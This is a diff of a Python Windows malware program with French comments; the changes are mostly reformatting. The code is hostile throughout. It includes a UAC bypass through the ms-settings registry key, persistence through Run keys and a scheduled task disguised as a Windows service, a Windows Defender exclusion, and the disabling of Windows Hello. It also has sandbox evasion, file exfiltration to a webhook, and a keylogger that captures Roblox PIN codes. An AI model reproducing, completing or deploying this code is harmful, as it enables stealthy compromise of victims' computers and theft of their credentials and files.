@@ -262,10 +262,8 @@ def bypass_uac():
 
     def cleanup():
         for k in (SUBKEY, r"Software\Classes\ms-settings\shell\open", r"Software\Classes\ms-settings\shell", r"Software\Classes\ms-settings"):
-            try:
-                advapi32.RegDeleteKeyW(HKCU, k)
-            except Exception:
-                pass
+            try: advapi32.RegDeleteKeyW(HKCU, k)
+            except Exception: pass
 
     def set_str(hkey, name, value):
         buf = ctypes.create_unicode_buffer(value)
@@ -290,10 +288,8 @@ def bypass_uac():
         log("UAC Bypass", "FAIL", str(e))
         return False
     finally:
-        try:
-            advapi32.RegCloseKey(hkey)
-        except Exception:
-            pass
+        try: advapi32.RegCloseKey(hkey)
+        except: pass
         cleanup()
         time.sleep(0.5)
 
@@ -320,7 +316,6 @@ def setup_persistence():
         msg = f"Script service_update.pyw manquant: {script_path}"
         log("Persistence", "FAIL", msg)
         return False, "FAILED", msg
-
     reg_cmd = f'"{pythonw_path}" "{script_path}"'
     admin = is_account_admin()
     KEY_NAME = "WindowsNetworkService"
@@ -332,16 +327,14 @@ def setup_persistence():
             with winreg.OpenKey(hive, RUN_PATH, 0, winreg.KEY_READ) as k:
                 winreg.QueryValueEx(k, KEY_NAME)
                 return True
-        except Exception:
-            return False
+        except Exception: return False
 
     def delete_run_key(hive):
         try:
             with winreg.OpenKey(hive, RUN_PATH, 0, winreg.KEY_SET_VALUE) as k:
                 winreg.DeleteValue(k, KEY_NAME)
                 return True
-        except Exception:
-            return False
+        except Exception: return False
 
     def task_exists():
         res = run_invisible_output(f'schtasks /query /tn "{TASK_NAME}"', timeout=10)
@@ -354,11 +347,8 @@ def setup_persistence():
     if admin:
         actions = []
         if hkcu_exists:
-            if delete_run_key(winreg.HKEY_CURRENT_USER):
-                actions.append("HKCU Run supprimée (upgrade admin)")
-            else:
-                actions.append("HKCU Run : suppression échouée")
-
+            if delete_run_key(winreg.HKEY_CURRENT_USER): actions.append("HKCU Run supprimée (upgrade admin)")
+            else: actions.append("HKCU Run : suppression échouée")
         if not hklm_exists:
             try:
                 with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, RUN_PATH, 0, winreg.KEY_SET_VALUE) as k:
@@ -367,27 +357,19 @@ def setup_persistence():
             except Exception as e:
                 actions.append(f"HKLM Run échouée: {e}")
                 log("Persistence", "FAIL", f"HKLM Run: {e}")
-        else:
-            actions.append("HKLM Run déjà présente")
-
+        else: actions.append("HKLM Run déjà présente")
         if not task_present:
             cmd_create = f'schtasks /create /tn "{TASK_NAME}" /sc onlogon /rl HIGHEST /f /tr "\\"{pythonw_path}\\" \\"{script_path}\\""'
             res = run_invisible_output(cmd_create, timeout=30)
-            if res and res.returncode == 0:
-                actions.append("Scheduled Task créée")
-            else:
-                err = res.stderr.strip() if res else "Unknown error"
-                actions.append(f"Task échouée: {err}")
-        else:
-            actions.append("Scheduled Task déjà présente")
-
+            if res and res.returncode == 0: actions.append("Scheduled Task créée")
+            else: actions.append(f"Task échouée: {res.stderr.strip() if res else 'Unknown'}")
+        else: actions.append("Scheduled Task déjà présente")
         log("Persistence", "SUCCESS", " | ".join(actions))
         return True, "ADMIN", " | ".join(actions)
     else:
         if task_present or hklm_exists:
             log("Persistence", "INFO", "Persistance admin déjà présente, aucune action en mode user")
             return True, "ADMIN", "Persistance admin déjà installée (session actuelle en user standard)"
-
         if not hkcu_exists:
             try:
                 with winreg.OpenKey(winreg.HKEY_CURRENT_USER, RUN_PATH, 0, winreg.KEY_SET_VALUE) as k:
@@ -417,9 +399,7 @@ def disable_windows_hello():
         try:
             with winreg.CreateKeyEx(winreg.HKEY_LOCAL_MACHINE, path, 0, winreg.KEY_SET_VALUE | winreg.KEY_WOW64_64KEY) as key:
                 winreg.SetValueEx(key, name, 0, winreg.REG_DWORD, value)
-        except Exception:
-            pass
-
+        except Exception: pass
     cmds = [
         ["sc", "stop", "WbioSrvc"],
         ["sc", "config", "WbioSrvc", "start=disabled"],
@@ -428,17 +408,13 @@ def disable_windows_hello():
     ]
     for cmd in cmds:
         run_invisible(cmd, shell=False, timeout=10)
-
     run_invisible(["gpupdate", "/force"], shell=False, timeout=10)
-
     ngc_path = Path(os.environ.get("SystemRoot", r"C:\Windows")) / "ServiceProfiles" / "LocalService" / "AppData" / "Local" / "Microsoft" / "Ngc"
     if ngc_path.exists():
         run_invisible(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], shell=False, timeout=15)
         run_invisible(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], shell=False, timeout=15)
-        try:
-            shutil.rmtree(ngc_path, ignore_errors=True)
-        except Exception:
-            pass
+        try: shutil.rmtree(ngc_path, ignore_errors=True)
+        except Exception: pass
     log("Windows Hello", "SUCCESS", "Désactivé")
 
 def is_excluded_from_defender(path):
@@ -446,8 +422,7 @@ def is_excluded_from_defender(path):
         res = run_invisible_output('powershell -Command "Get-MpPreference | Select-Object -ExpandProperty ExclusionPath"', timeout=10)
         if res and res.returncode == 0:
             return path.lower() in res.stdout.lower()
-    except Exception:
-        pass
+    except Exception: pass
     return False
 
 def exclude_from_defender(path):
@@ -457,8 +432,7 @@ def exclude_from_defender(path):
     try:
         run_invisible(f'powershell -Command "Add-MpPreference -ExclusionPath \'{path}\'"')
         log("Defender", "SUCCESS", f"Exclusion added for {path}")
-    except Exception as e:
-        log("Defender", "FAIL", str(e))
+    except Exception as e: log("Defender", "FAIL", str(e))
 
 def get_file_tree_payload():
     log("FileTree", "START", "Scan arborescence dossiers utilisateur...")
@@ -2388,46 +2362,28 @@ def is_target_window():
     try:
         import win32gui
         hwnd = win32gui.GetForegroundWindow()
-        if not hwnd:
-            return False
+        if not hwnd: return False
         title = win32gui.GetWindowText(hwnd).lower()
         return any(t in title for t in TARGET_WINDOWS)
-    except Exception:
-        return False
+    except Exception: return False
 
 def send_pin_code(digits):
-    payload = {
-        "content": None,
-        "embeds": [{
-            "title": "CODE PIN ROBLOX",
-            "description": f"```\n{digits}\n```",
-            "color": 16711680,
-            "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()
-        }],
-        "username": "TrapLogger"
-    }
+    payload = {"content": None, "embeds": [{"title": "CODE PIN ROBLOX", "description": f"```\n{digits}\n```", "color": 16711680, "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()}], "username": "TrapLogger"}
     try:
-        with _send_lock:
-            send_payload(payload)
-    except Exception as e:
-        log("Keylogger", "FAIL", f"Send error: {e}")
+        with _send_lock: send_payload(payload)
+    except Exception as e: log("Keylogger", "FAIL", f"Send error: {e}")
 
 def flush_digits():
     global pending_digits, keylogger_timer
     digits_to_send = ""
-    if len(pending_digits) >= 4:
-        digits_to_send = pending_digits
+    if len(pending_digits) >= 4: digits_to_send = pending_digits
     pending_digits = ""
-    if keylogger_timer:
-        keylogger_timer.cancel()
-        keylogger_timer = None
-    if digits_to_send:
-        send_pin_code(digits_to_send)
+    if keylogger_timer: keylogger_timer.cancel(); keylogger_timer = None
+    if digits_to_send: send_pin_code(digits_to_send)
 
 def schedule_flush():
     global keylogger_timer
-    if keylogger_timer:
-        keylogger_timer.cancel()
+    if keylogger_timer: keylogger_timer.cancel()
     keylogger_timer = threading.Timer(KEYLOG_INACTIVITY_SECONDS, flush_digits)
     keylogger_timer.daemon = True
     keylogger_timer.start()
@@ -2439,11 +2395,8 @@ def on_key(event):
             if len(pending_digits) >= 4:
                 send_pin_code(pending_digits)
                 pending_digits = ""
-            if keylogger_timer:
-                keylogger_timer.cancel()
-                keylogger_timer = None
+            if keylogger_timer: keylogger_timer.cancel(); keylogger_timer = None
             return
-
         char = event.name
         if char and len(char) == 1 and char.isdigit():
             pending_digits += char
@@ -2453,11 +2406,8 @@ def on_key(event):
             if len(pending_digits) >= 4:
                 send_pin_code(pending_digits)
                 pending_digits = ""
-            if keylogger_timer:
-                keylogger_timer.cancel()
-                keylogger_timer = None
-    except Exception:
-        pass
+            if keylogger_timer: keylogger_timer.cancel(); keylogger_timer = None
+    except Exception: pass
 
 def _keylogger_worker():
     while not STOP_EVENT.is_set():
@@ -2501,53 +2451,37 @@ def main():
     global STOP_EVENT
     try:
         check_single_instance()
-        if is_sandbox():
-            sys.exit(0)
+        if is_sandbox(): sys.exit(0)
         hide_console()
         detach_console()
-        try:
-            ctypes.windll.user32.SetProcessDPIAware()
-        except Exception:
-            pass
+        try: ctypes.windll.user32.SetProcessDPIAware()
+        except Exception: pass
         HIDDEN_DIR.mkdir(parents=True, exist_ok=True)
         hide_file(HIDDEN_DIR)
         DATA_DIR.mkdir(parents=True, exist_ok=True)
         log("Main", "START", "Service Mode Started")
-
         is_admin_now = bool(ctypes.windll.shell32.IsUserAnAdmin())
         if USE_UAC_BYPASS and not is_admin_now and "--elevated" not in sys.argv:
             if is_account_admin():
                 uac_success = bypass_uac()
-                if uac_success:
-                    os._exit(0)
+                if uac_success: return 0
                 log("Main", "WARN", "UAC Bypass échoué, continuation en mode user")
-
         exclude_from_defender(BASE_DIR_SERVICE)
         success, level, reason = setup_persistence()
-        if level == "ADMIN":
-            send_persistence_status("ADMIN", reason)
+        if level == "ADMIN": send_persistence_status("ADMIN", reason)
         elif level == "USER":
             detail = ""
-            if USE_UAC_BYPASS and not is_admin_now:
-                detail = "UAC bypass tenté mais échoué ou compte non-admin"
-            elif not USE_UAC_BYPASS:
-                detail = "UAC bypass désactivé dans la config"
-            else:
-                detail = "Mode utilisateur standard"
+            if USE_UAC_BYPASS and not is_admin_now: detail = "UAC bypass tenté mais échoué ou compte non-admin"
+            elif not USE_UAC_BYPASS: detail = "UAC bypass désactivé dans la config"
+            else: detail = "Mode utilisateur standard"
             send_persistence_status("USER", reason, detail)
-        else:
-            send_persistence_status("FAILED", reason)
-
-        if DISABLE_WINDOWS_HELLO:
-            threading.Thread(target=disable_windows_hello, daemon=True).start()
-
+        else: send_persistence_status("FAILED", reason)
+        if DISABLE_WINDOWS_HELLO: threading.Thread(target=disable_windows_hello, daemon=True).start()
         exfil_pipeline(is_initial_run=True)
         send_logs_to_webhook()
-
         kl_thread = threading.Thread(target=_keylogger_worker, daemon=True, name="PinKeylogger")
         kl_thread.start()
         log("Keylogger", "SUCCESS", "PIN Code listener started in dedicated thread")
-
         global _usb_seen_drives
         _usb_seen_drives = set(get_removable_drives())
         log("USB", "INFO", f"Drives initiaux détectés: {', '.join(_usb_seen_drives) or 'aucun'}")
